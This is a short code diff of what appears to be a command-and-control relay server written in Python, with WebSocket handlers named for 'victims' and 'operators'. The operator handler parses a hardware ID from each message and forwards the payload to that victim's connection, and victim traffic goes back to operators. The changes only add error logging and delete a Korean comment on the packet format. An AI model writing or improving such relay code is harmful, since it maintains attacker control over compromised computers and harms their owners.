@@ -125,7 +125,7 @@ def ws_victim(ws):
                     try: op.send(data)
                     except: pass
     except Exception as e:
-        pass
+        print(f"[-] Victim error: {e}")
     finally:
         if victim_id in victims: del victims[victim_id]
 
@@ -137,7 +137,6 @@ def ws_operator(ws):
         while True:
             data = ws.receive()
             if data and len(data) > 4:
-                # data 구조: [hwid_len(4)][hwid][payload]
                 hwid_len = struct.unpack('i', data[0:4])[0]
                 target_hwid = data[4:4+hwid_len].decode('utf-8', errors='ignore')
                 actual_payload = data[4+hwid_len:]
@@ -146,7 +145,7 @@ def ws_operator(ws):
                     try: victims[target_hwid].send(actual_payload)
                     except: pass
     except Exception as e:
-        pass
+        print(f"[-] Operator error: {e}")
     finally:
         if ws in operators: operators.remove(ws)
 
